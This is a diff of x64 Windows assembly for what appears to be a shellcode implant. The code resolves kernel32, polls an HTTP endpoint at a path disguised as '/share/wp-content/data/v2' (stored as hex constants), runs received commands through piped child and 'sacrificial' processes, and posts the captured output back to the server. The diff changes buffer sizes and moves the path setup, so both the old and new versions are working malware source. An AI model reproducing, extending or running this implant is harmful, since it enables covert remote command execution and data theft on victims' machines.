@@ -1,7 +1,7 @@
 start:
     cld
     mov rbp, rsp
-    sub rsp, 32768
+    sub rsp, 16384
     and rsp, 0xFFFFFFFFFFFFFFF0
 
 resolve_kernel32:
@@ -173,16 +173,6 @@ internet_open:
     jz executor_exit
     mov r14, rax
 
-init_get_path:
-    mov rax, 0x772f65726168732f
-    mov [rbp - 1024], rax
-    mov rax, 0x6e65746e6f632d70
-    mov [rbp - 1016], rax
-    mov rax, 0x762f617461642f74
-    mov [rbp - 1008], rax
-    mov ax, 0x0032
-    mov word ptr [rbp - 1000], ax
-
 executor_loop:
     mov rax, 0x7FFE0008
     mov eax, dword ptr [rax]
@@ -225,9 +215,17 @@ internet_connect:
 open_get_request:
     mov eax, 0x00544547
     mov dword ptr [rbp - 320], eax
-
-    lea r8, [rbp - 1024]
     lea rdx, [rbp - 320]
+
+    mov rax, 0x772f65726168732f
+    mov [rbp - 1024], rax
+    mov rax, 0x6e65746e6f632d70
+    mov [rbp - 1016], rax
+    mov rax, 0x762f617461642f74
+    mov [rbp - 1008], rax
+    mov ax, 0x0000000000000032
+    mov word ptr [rbp - 1000], ax
+    lea r8, [rbp - 1024]
 
     mov rcx, r15
     xor r9, r9
@@ -313,7 +311,7 @@ execute_with_pipes:
     lea rcx, [rbp - 136]
     lea rdx, [rbp - 144]
     lea r8, [rbp - 400]
-    mov r9d, 65536
+    xor r9, r9
 
     sub rsp, 32
     call [rbp - 32]
@@ -403,7 +401,7 @@ read_output_loop:
     cmp dword ptr [rbp - 160], 0
     je read_done
 
-    lea rdx, [rbp - 20192]
+    lea rdx, [rbp - 12192]
     add rdx, [rbp - 152]
     mov rcx, [rbp - 136]
     mov r8, 8000
@@ -422,7 +420,7 @@ read_output_loop:
     jz read_done
 
     add [rbp - 152], rax
-    cmp qword ptr [rbp - 152], 16000
+    cmp qword ptr [rbp - 152], 8000
     jb read_output_loop
 
 read_done:
@@ -506,7 +504,7 @@ send_post_request:
     xor r9, r9
     jmp post_send
 post_body_ptr:
-    lea r9, [rbp - 20192]
+    lea r9, [rbp - 12192]
 post_send:
     sub rsp, 48
     mov qword ptr [rsp + 32], rax
@@ -535,7 +533,7 @@ remote_sacrificial_exec:
     lea rcx, [rbp - 136]
     lea rdx, [rbp - 144]
     lea r8, [rbp - 400]
-    mov r9d, 65536
+    xor r9, r9
     sub rsp, 32
     call [rbp - 32]
     add rsp, 32
@@ -662,7 +660,7 @@ remote_se_read_loop:
     cmp dword ptr [rbp - 160], 0
     je remote_se_read_done
 
-    lea rdx, [rbp - 20192]
+    lea rdx, [rbp - 12192]
     add rdx, [rbp - 152]
     mov rcx, [rbp - 136]
     mov r8, 8000
@@ -677,7 +675,7 @@ remote_se_read_loop:
     test eax, eax
     jz remote_se_read_done
     add [rbp - 152], rax
-    cmp qword ptr [rbp - 152], 16000
+    cmp qword ptr [rbp - 152], 8000
     jb remote_se_read_loop
 
 remote_se_read_done:
@@ -885,7 +883,7 @@ asm_req_already_closed:
     lea rcx, [rbp - 136]
     lea rdx, [rbp - 144]
     xor r8, r8
-    mov r9d, 65536
+    xor r9, r9
     sub rsp, 32
     call [rbp - 32]
     add rsp, 32
@@ -943,7 +941,7 @@ read_assembly_output:
     cmp dword ptr [rbp - 160], 0
     je assembly_read_done
 
-    lea rdx, [rbp - 20192]
+    lea rdx, [rbp - 12192]
     add rdx, [rbp - 152]
     mov rcx, [rbp - 136]
     mov r8, 8000
@@ -958,7 +956,7 @@ read_assembly_output:
     test eax, eax
     jz assembly_read_done
     add [rbp - 152], rax
-    cmp qword ptr [rbp - 152], 16000
+    cmp qword ptr [rbp - 152], 8000
     jb read_assembly_output
 
 assembly_read_done:
